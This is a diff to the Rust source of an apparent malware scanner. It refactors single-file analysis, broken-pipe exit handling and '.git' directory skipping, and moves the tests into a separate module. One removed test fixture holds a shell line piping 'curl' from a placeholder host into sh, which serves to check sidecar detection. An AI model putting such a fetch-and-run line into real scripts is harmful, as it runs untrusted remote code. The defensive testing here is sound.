@@ -411,25 +411,13 @@ fn scan_partitioned(
             pass();
         };
 
-        // A single artifact has no file-count bar, so its static analysis —
-        // extraction, disassembly, per-member scoring — would run with nothing
-        // on screen for however many seconds it takes. Analyze it directly
-        // with a spinner instead of through the streaming API, dropping the
-        // spinner before `record` so its fetch tree and final render own the
-        // terminal cleanly.
+        // A single artifact is analyzed directly, under a spinner, rather
+        // than through the streaming API.
         if let ([path], true) = (
             files,
             alone && session.config.format() == OutputFormat::Terminal,
         ) {
-            let label = path.file_name().map_or_else(
-                || path.display().to_string(),
-                |n| n.to_string_lossy().into_owned(),
-            );
-            let spinner = Spinner::start(&label);
-            let analyzed = cleave::analyze_file(path, &named_target_opts(&session.opts))
-                .with_context(|| format!("cleave analysis of {}", path.display()));
-            drop(spinner);
-            record(path, analyzed, true);
+            record(path, analyze_alone(path, &session.opts), true);
             return Ok(());
         }
         // The two batches differ in exactly one way: a file the operator
@@ -479,6 +467,20 @@ fn scan_partitioned(
         }
         Ok(())
     })
+}
+
+/// Analyze the one named file a terminal scan is of, under a spinner: it has
+/// no file-count bar, so its static analysis would otherwise run with nothing
+/// on screen. The spinner is gone before the result is recorded, so its fetch
+/// tree and final render own the terminal.
+fn analyze_alone(path: &Path, opts: &AnalysisOptions) -> Result<AnalysisReport> {
+    let label = path.file_name().map_or_else(
+        || path.display().to_string(),
+        |n| n.to_string_lossy().into_owned(),
+    );
+    let _spinner = Spinner::start(&label);
+    cleave::analyze_file(path, &named_target_opts(opts))
+        .with_context(|| format!("cleave analysis of {}", path.display()))
 }
 
 /// Bytes fetched for `scan url` or `scan purl`, and where they came from.
@@ -1196,19 +1198,23 @@ impl<'a> Session<'a> {
         let summary = self.tally.summary(self.started);
         if self.broken_pipe.load(Ordering::Relaxed) {
             // The reader went away (`atomscan … | head`), so nothing more is
-            // printed. A verdict already reached still decides the exit status:
-            // under `pipefail` a hostile file must not read as success because
-            // the consumer stopped reading.
-            if summary.hostile > 0 || summary.suspicious > 0 {
+            // printed. Anything already reached that decides a non-zero exit
+            // still decides it: under `pipefail` a flagged file or an error
+            // must not read as success because the consumer stopped reading.
+            // Otherwise the files never reached are in no tally, so the scan
+            // ends in the error, never as a clean one.
+            if reached_a_verdict(&summary) {
                 tracing::info!(
                     hostile = summary.hostile,
                     suspicious = summary.suspicious,
-                    "stdout closed; exiting on the verdicts already reached",
+                    dual_use = summary.dual_use,
+                    errors = summary.errors,
+                    "stdout closed; exiting on what was already reached",
                 );
                 return Ok(summary);
             }
             return Err(io::Error::from(io::ErrorKind::BrokenPipe))
-                .context("writing scan results to stdout");
+                .context("stdout closed before every file was analyzed");
         }
         if self.config.format() == OutputFormat::Terminal {
             crate::output::print_summary(&summary);
@@ -1224,6 +1230,16 @@ impl<'a> Session<'a> {
         }
         Ok(summary)
     }
+}
+
+/// Whether `summary` already decides a non-zero exit status: a file flagged
+/// or ruled dual-use, an error, or a degraded YARA engine.
+fn reached_a_verdict(summary: &ScanSummary) -> bool {
+    summary.hostile > 0
+        || summary.suspicious > 0
+        || summary.dual_use > 0
+        || summary.errors > 0
+        || cleave::yara_engine::yara_degradation().is_some()
 }
 
 /// Static issues remain reviewable when the model grades the artifact benign.
@@ -1396,7 +1412,7 @@ fn encode_result(r: &ScanResult, config: &ScanConfig) -> io::Result<Vec<u8>> {
             out.push(b'\n');
         }
         OutputFormat::JsonFull => {
-            out = r.full_body(config.all_members()).ok_or_else(|| {
+            out = r.full_body(config.members()).ok_or_else(|| {
                 io::Error::other("result could not be written in the full JSON format")
             })?;
         }
@@ -1645,7 +1661,7 @@ fn discover_files(dir: &Path, errors: &AtomicU32) -> Vec<PathBuf> {
     walkdir::WalkDir::new(dir)
         .follow_links(false)
         .into_iter()
-        .filter_entry(|e| !(e.file_type().is_dir() && e.file_name() == ".git"))
+        .filter_entry(|e| !(e.file_type().is_dir() && git_object_store(e.path())))
         .filter_map(|entry| match entry {
             Ok(e) => Some(e),
             Err(err) => {
@@ -1661,6 +1677,18 @@ fn discover_files(dir: &Path, errors: &AtomicU32) -> Vec<PathBuf> {
         .filter(|e| e.file_type().is_file())
         .map(walkdir::DirEntry::into_path)
         .collect()
+}
+
+/// Whether a directory walk passes over `dir`: a git object store (an
+/// `objects` directory anywhere under `.git`, submodules' included), which is
+/// compressed history, not files. Everything else under `.git` is walked:
+/// `hooks/*` and `config` (`core.fsmonitor`, `core.hooksPath`) run code in a
+/// copied or extracted repository.
+pub(crate) fn git_object_store(dir: &Path) -> bool {
+    dir.file_name().is_some_and(|name| name == "objects")
+        && dir
+            .parent()
+            .is_some_and(|parent| parent.components().any(|c| c.as_os_str() == ".git"))
 }
 
 /// Whether `path` is a collector's capture record (`<artifact>.forage.json`)
@@ -1694,7 +1722,7 @@ fn is_attached_sidecar(path: &Path) -> bool {
             record
                 .pointer("/artifact/sha256")?
                 .as_str()
-                .map(|sha| sha.len() == 64 && sha.bytes().all(|b| b.is_ascii_hexdigit()))
+                .map(crate::digest::is_sha256)
         })
         .unwrap_or(false)
 }
@@ -1811,295 +1839,4 @@ fn file_touched_within(path: &Path, window: Duration, now: SystemTime) -> bool {
 }
 
 #[cfg(test)]
-mod tests {
-    use super::*;
-
-    /// Named files and walked files are kept apart, a path that is neither
-    /// is an error, and only one named file with nothing else is "alone".
-    #[test]
-    fn targets_keep_named_and_walked_files_apart() {
-        let dir = tempfile::tempdir().expect("tempdir");
-        let named = dir.path().join("named.txt");
-        std::fs::write(&named, "x").expect("write");
-        let walked = dir.path().join("walked");
-        std::fs::create_dir_all(walked.join("deep")).expect("mkdir");
-        std::fs::write(walked.join("deep/found.txt"), "y").expect("write");
-        let absent = dir.path().join("absent");
-
-        let targets = Targets::of(&[named.clone(), walked.clone(), absent]);
-        assert_eq!(targets.files, std::slice::from_ref(&named));
-        assert_eq!(targets.dir_files, [walked.join("deep/found.txt")]);
-        assert_eq!(targets.errors, 1);
-        assert!(!targets.alone(), "a directory came with it");
-
-        assert!(Targets::of(std::slice::from_ref(&named)).alone());
-        assert!(!Targets::of(&[named.clone(), named]).alone());
-        assert!(
-            !Targets::of(&[walked]).alone(),
-            "one walked file is a batch"
-        );
-    }
-
-    /// Replaying every file is something only a scan with files can do, and
-    /// one file left to analyze is enough to need the rules.
-    #[test]
-    fn replays_answer_for_all_only_when_no_file_is_left() {
-        let hashed = |replay: Option<&str>| {
-            Some(Hashed {
-                sha256: "ab".repeat(32),
-                replay: replay.map(|json| serde_json::from_str(json).expect("a replay")),
-            })
-        };
-        let kept = || {
-            hashed(Some(
-                r#"{"at":0,"expires":false,"label":"a.bin","class":0,"severe":false,
-                    "flagged_candidates":0,"notes":"","output":null}"#,
-            ))
-        };
-        let replays = |files, dir_files| Replays { files, dir_files };
-        assert!(!Replays::default().answer_all(), "no file, no answer");
-        assert!(replays(vec![kept()], vec![]).answer_all());
-        assert!(replays(vec![kept()], vec![kept(), kept()]).answer_all());
-        assert!(!replays(vec![kept()], vec![kept(), None]).answer_all());
-        assert!(!replays(vec![kept()], vec![hashed(None)]).answer_all());
-        assert!(!replays(vec![None], vec![]).answer_all());
-    }
-
-    #[test]
-    fn discovery_keeps_dot_git_lookalikes_and_skips_only_the_object_store() {
-        let dir = tempfile::tempdir().expect("tempdir");
-        for name in [
-            ".git/config",
-            ".github/workflows/ci.yml",
-            ".gitlab-ci.yml",
-            ".gitmodules",
-        ] {
-            let path = dir.path().join(name);
-            std::fs::create_dir_all(path.parent().expect("parent")).expect("mkdir");
-            std::fs::write(&path, "x").expect("write");
-        }
-        let errors = AtomicU32::new(0);
-        let mut found: Vec<PathBuf> = discover_files(dir.path(), &errors)
-            .into_iter()
-            .map(|p| {
-                p.strip_prefix(dir.path())
-                    .expect("under root")
-                    .to_path_buf()
-            })
-            .collect();
-        found.sort();
-        assert_eq!(
-            found,
-            [".github/workflows/ci.yml", ".gitlab-ci.yml", ".gitmodules"].map(PathBuf::from)
-        );
-        assert_eq!(errors.load(Ordering::Relaxed), 0);
-
-        // A scan rooted inside `.github` must still find its files.
-        let rooted = discover_files(&dir.path().join(".github"), &errors);
-        assert_eq!(rooted.len(), 1);
-    }
-
-    #[cfg(unix)]
-    #[test]
-    fn discovery_counts_unreadable_directories_as_errors() {
-        use std::os::unix::fs::PermissionsExt;
-        let dir = tempfile::tempdir().expect("tempdir");
-        let locked = dir.path().join("locked");
-        std::fs::create_dir(&locked).expect("mkdir");
-        std::fs::write(locked.join("payload.sh"), "x").expect("write");
-        std::fs::set_permissions(&locked, std::fs::Permissions::from_mode(0o000)).expect("chmod");
-        // Root reads through any mode; there is nothing to prove there.
-        let readable = std::fs::read_dir(&locked).is_ok();
-        let errors = AtomicU32::new(0);
-        let found = discover_files(dir.path(), &errors);
-        std::fs::set_permissions(&locked, std::fs::Permissions::from_mode(0o755)).expect("chmod");
-        if !readable {
-            assert!(found.is_empty());
-            assert_eq!(errors.load(Ordering::Relaxed), 1);
-        }
-    }
-
-    #[test]
-    fn static_dependency_findings_survive_benign_verdict_display_filter() {
-        let finding = super::super::TopFinding {
-            id: "objectives/impact/test::issue".into(),
-            crit: cleave::Criticality::Suspicious,
-            conf: 0.99,
-            desc: "Dependency issue".into(),
-        };
-        let mut members = super::super::MemberEvals::new();
-        members.insert(
-            1,
-            super::super::EmbeddedFile {
-                id: 1,
-                sha256: "dep".into(),
-                path: "dependency.js".into(),
-                file_type: "javascript".into(),
-                classification: Classification::Benign,
-                probability: 0.01,
-                threshold: 0.9,
-                level: crate::model::Level::Clean,
-                model_scores: vec![],
-                skipped_models: vec![],
-                formula: String::new(),
-                top_findings: vec![finding.clone()],
-                floor: None,
-            },
-        );
-        let hostile_only = DisplayFilter {
-            hostile: true,
-            suspicious: false,
-            benign: false,
-        };
-        assert!(findings_match_filter(
-            DisplayFilter::alerts_only(),
-            &[],
-            &members
-        ));
-        assert!(!findings_match_filter(hostile_only, &[], &members));
-        assert!(findings_match_filter(
-            DisplayFilter::alerts_only(),
-            &[finding],
-            &Default::default()
-        ));
-        let finding = &mut members.get_mut(&1).unwrap().top_findings[0];
-        finding.crit = cleave::Criticality::Notable;
-        assert!(!findings_match_filter(
-            DisplayFilter::alerts_only(),
-            &[],
-            &members
-        ));
-        members.get_mut(&1).unwrap().top_findings[0].crit = cleave::Criticality::Hostile;
-        assert!(findings_match_filter(hostile_only, &[], &members));
-    }
-
-    /// A file written inside the known-good freshness window is analyzed
-    /// whatever vouches for it; one written more than an hour ago is not held
-    /// back, and neither is one whose metadata cannot be read.
-    #[test]
-    fn file_touched_within_flags_fresh_and_ignores_old_and_missing() {
-        let dir = tempfile::tempdir().unwrap();
-        let f = dir.path().join("x.txt");
-        std::fs::write(&f, b"hi").unwrap();
-        let now = SystemTime::now();
-        assert_eq!(KNOWN_GOOD_FRESH, Duration::from_hours(1));
-        // Just-written file is within the window, and still is half an hour on.
-        assert!(file_touched_within(&f, KNOWN_GOOD_FRESH, now));
-        let soon = now + Duration::from_mins(30);
-        assert!(file_touched_within(&f, KNOWN_GOOD_FRESH, soon));
-        // Evaluated from a clock two hours ahead, every timestamp is outside
-        // the window — the not-recent (skip-eligible) case.
-        let later = now + Duration::from_hours(2);
-        assert!(!file_touched_within(&f, KNOWN_GOOD_FRESH, later));
-        // Unreadable metadata (e.g. a fetched artifact's synthetic path) is treated
-        // as not-recent, so the normal known-good skip still applies.
-        assert!(!file_touched_within(
-            &dir.path().join("does-not-exist"),
-            KNOWN_GOOD_FRESH,
-            now
-        ));
-    }
-
-    /// A target the operator named is never handed to cleave with a skip
-    /// predicate: the bless is a bulk shortcut for directory walks and fetched
-    /// dependencies, and answering "scan this file" from one returns a lookup
-    /// where an analysis was asked for. The directory-walk options keep theirs.
-    #[test]
-    fn named_target_opts_drop_the_skip_predicate_and_keep_everything_else() {
-        let walk = cleave::AnalysisOptions {
-            slow_rule_ms: 1234,
-            skip_predicate: Some(cleave::SkipPredicate(Arc::new(|_, _| true))),
-            ..Default::default()
-        };
-        assert!(
-            walk.skip_predicate.is_some(),
-            "a directory walk keeps the known-good shortcut"
-        );
-
-        let named = named_target_opts(&walk);
-        assert!(
-            named.skip_predicate.is_none(),
-            "a named target must be analyzed on its own merits"
-        );
-        // Only the predicate moves; everything else the caller configured has to
-        // survive, or a named file would be analyzed under different settings
-        // than the same file found by walking its parent directory.
-        assert_eq!(named.slow_rule_ms, walk.slow_rule_ms);
-    }
-
-    /// A directory walk finds every file, capture records included: a record
-    /// may carry a payload, so nothing is skipped unanalyzed. Which of them are
-    /// sidecars is decided per file, and only under `--enable-sidecar`: a
-    /// small JSON record beside the artifact it names. A file merely *named*
-    /// like one is an ordinary file.
-    #[test]
-    fn directory_walk_finds_sidecars_and_tells_them_apart() {
-        let dir = tempfile::tempdir().expect("tempdir");
-        let record = format!(r#"{{"artifact":{{"sha256":"{}"}}}}"#, "ab".repeat(32));
-        for (name, body) in [
-            ("evil-1.0.0.tgz", "{}"),
-            ("evil-1.0.0.tgz.forage.json", record.as_str()),
-            ("orphan.tgz.forage.json", record.as_str()),
-            ("notes.json", "{}"),
-            ("lib.so", "{}"),
-            (
-                "lib.so.forage.json",
-                "#!/bin/sh\ncurl -s https://x.invalid | sh\n",
-            ),
-        ] {
-            std::fs::write(dir.path().join(name), body).expect("write");
-        }
-        let mut found: Vec<String> = super::discover_files(dir.path(), &AtomicU32::new(0))
-            .iter()
-            .filter_map(|p| p.file_name()?.to_str().map(String::from))
-            .collect();
-        found.sort();
-        assert_eq!(
-            found,
-            vec![
-                "evil-1.0.0.tgz".to_string(),
-                "evil-1.0.0.tgz.forage.json".to_string(),
-                "lib.so".to_string(),
-                "lib.so.forage.json".to_string(),
-                "notes.json".to_string(),
-                "orphan.tgz.forage.json".to_string(),
-            ]
-        );
-        let sidecar = |name: &str| super::is_attached_sidecar(&dir.path().join(name));
-        assert!(
-            sidecar("evil-1.0.0.tgz.forage.json"),
-            "a record beside its artifact"
-        );
-        // Named like a record, but a script.
-        assert!(!sidecar("lib.so.forage.json"));
-        // Nothing on disk is described by it.
-        assert!(!sidecar("orphan.tgz.forage.json"));
-        assert!(!sidecar("notes.json"));
-        assert!(!sidecar("evil-1.0.0.tgz"));
-    }
-
-    /// A sidecar is bookkeeping: a clean one is neither shown nor filed, one
-    /// that raises anything is shown, and only a hostile one is filed on
-    /// hopper as a sample.
-    #[test]
-    fn a_sidecar_is_shown_when_it_raises_something_and_filed_only_when_hostile() {
-        use super::SidecarPolicy;
-        let policy = |shown, filed| SidecarPolicy { shown, filed };
-        assert_eq!(
-            SidecarPolicy::new(Classification::Benign, false),
-            policy(false, false)
-        );
-        assert_eq!(
-            SidecarPolicy::new(Classification::Benign, true),
-            policy(true, false)
-        );
-        assert_eq!(
-            SidecarPolicy::new(Classification::Suspicious, false),
-            policy(true, false)
-        );
-        assert_eq!(
-            SidecarPolicy::new(Classification::Hostile, false),
-            policy(true, true)
-        );
-    }
-}
+mod tests;
